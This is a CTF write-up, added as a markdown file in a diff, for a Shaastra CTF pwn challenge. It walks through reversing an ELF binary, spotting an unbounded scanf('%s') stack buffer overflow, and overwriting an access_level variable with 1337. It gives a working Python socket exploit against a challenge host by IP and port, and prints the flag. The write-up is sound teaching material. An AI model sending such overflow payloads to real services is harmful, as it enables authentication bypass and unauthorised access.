@@ -1,0 +1,270 @@
+# ERROR 404! – Shaastra CTF Writeup
+
+**Category:** Pwn  
+
+**Challenge:** Shaastra CTF  
+**Flag:** `Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}`
+
+## 1. Challenge Description
+
+The challenge provides an ELF binary named `err`. The program asks for a username, but entering a normal username results in an `ERROR 404!` message.
+
+The objective is to inspect the binary, identify the vulnerability, bypass the authentication check, and retrieve the flag from the remote server.
+
+Remote service:
+
+```bash
+nc 34.100.195.217 5001
+```
+
+## 2. Initial Binary Analysis
+
+First, I checked the binary type:
+
+```bash
+file err
+```
+
+Output:
+
+```text
+ELF 64-bit LSB executable, x86-64
+```
+
+Next, I searched for interesting strings:
+
+```bash
+strings -a err
+```
+
+Some interesting strings appeared:
+
+```text
+Enter your username:
+flag.txt
+y0u'v3 g0t 1t ! Fl@g: %s
+flag.txt missing on server
+Error 404 !
+```
+
+These strings reveal the program's behavior:
+
+- It asks for a username.
+- It checks an access condition.
+- If successful, it opens `flag.txt`.
+- Otherwise, it displays `Error 404 !`.
+
+This suggested that the program contains an authentication check that needs to be bypassed.
+
+## 3. Reverse Engineering
+
+I used `objdump` to inspect the assembly:
+
+```bash
+objdump -d -Mintel err
+```
+
+I focused on the `vuln()` function.
+
+The important instructions were:
+
+```asm
+mov DWORD PTR [rbp-0x4],0x0
+```
+
+This initializes a local integer variable to zero.
+
+Next:
+
+```asm
+lea rax,[rbp-0x50]
+```
+
+This loads the address of the input buffer.
+
+The program then calls:
+
+```asm
+call __isoc23_scanf@plt
+```
+
+The format string used by this call is `%s`.
+
+The important issue is that `%s` does not specify a maximum input length. Therefore, a sufficiently long username can overflow the allocated buffer and overwrite nearby stack variables.
+
+## 4. Identify the Authentication Condition
+
+After accepting the input, the program executes:
+
+```asm
+cmp DWORD PTR [rbp-0x4],0x539
+jne 4012e0
+```
+
+This is the most important part of the challenge.
+
+The program compares the local integer variable against:
+
+```text
+0x539
+```
+
+Converting hexadecimal to decimal:
+
+```python
+print(0x539)
+```
+
+Output:
+
+```text
+1337
+```
+
+Therefore, the authentication condition is:
+
+```c
+if (access_level == 1337)
+{
+    // Read and display flag.txt
+}
+else
+{
+    // Display Error 404!
+}
+```
+
+The binary's debug information identifies the integer variable as `access_level`.
+
+Initially, this variable is zero. We need to overwrite it with `1337`.
+
+## 5. Calculate the Buffer Overflow Offset
+
+From the assembly, we identified the following stack locations:
+
+| Variable | Stack location |
+|---|---|
+| Input buffer | `rbp - 0x50` |
+| Access level | `rbp - 0x4` |
+
+Calculate the distance:
+
+```text
+0x50 - 0x04 = 0x4C
+```
+
+Convert hexadecimal to decimal:
+
+```text
+0x4C = 76
+```
+
+Therefore, we need:
+
+- 76 bytes to reach the `access_level` variable.
+- 4 bytes to overwrite it with the value `1337`.
+
+The required payload structure is:
+
+```text
+[A × 76] + [1337]
+```
+
+Since the binary runs on x86-64, integer values are stored in little-endian format.
+
+The decimal value `1337` is:
+
+```text
+1337 = 0x00000539
+```
+
+Its little-endian representation is:
+
+```text
+\x39\x05\x00\x00
+```
+
+The final payload is:
+
+```python
+b"A" * 76 + b"\x39\x05\x00\x00"
+```
+
+This overwrites the access-level variable without needing to overwrite the return address.
+
+## 6. Exploit the Remote Service
+
+Using `nc` is useful for connecting to the service, but manually typing the payload is inconvenient because it contains null bytes.
+
+Instead, I used Python's socket library to send the raw bytes.
+
+Create a file named `exploit.py`:
+
+```python
+import socket
+import struct
+
+HOST = "34.100.195.217"
+PORT = 5001
+
+# Create the payload
+payload = b"A" * 76
+payload += struct.pack("<I", 1337)
+payload += b"\n"
+
+# Connect to the remote service
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((HOST, PORT))
+
+# Receive the initial prompt
+print(s.recv(1024).decode(errors="replace"))
+
+# Send the exploit payload
+s.sendall(payload)
+
+# Receive the server response
+while True:
+    data = s.recv(4096)
+
+    if not data:
+        break
+
+    print(data.decode(errors="replace"), end="")
+
+s.close()
+```
+
+Run the exploit:
+
+```bash
+python3 exploit.py
+```
+
+The payload overwrites the access-level variable with `1337`, allowing the program to pass its authentication check.
+
+The program then opens `flag.txt` and displays its contents.
+
+## 7. Final Flag
+
+```text
+Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}
+```
+
+## 8. Conclusion
+
+This challenge demonstrates a classic stack-based buffer overflow.
+
+The program used an unsafe `scanf("%s", buffer)` call without limiting the input length. By providing 76 padding bytes followed by the little-endian representation of `1337`, I could overwrite the `access_level` variable and bypass the authentication condition.
+
+The important lesson is that a buffer overflow does not always require control-flow hijacking. Sometimes, overwriting a nearby variable is enough to bypass an authentication check.
+
+**Key Concepts:**
+- ELF binary analysis
+- Linux reverse engineering
+- `strings` and `objdump`
+- x86-64 assembly
+- Stack memory layout
+- Buffer overflow
+- Little-endian representation
+- Authentication bypass
+- Python socket exploitation
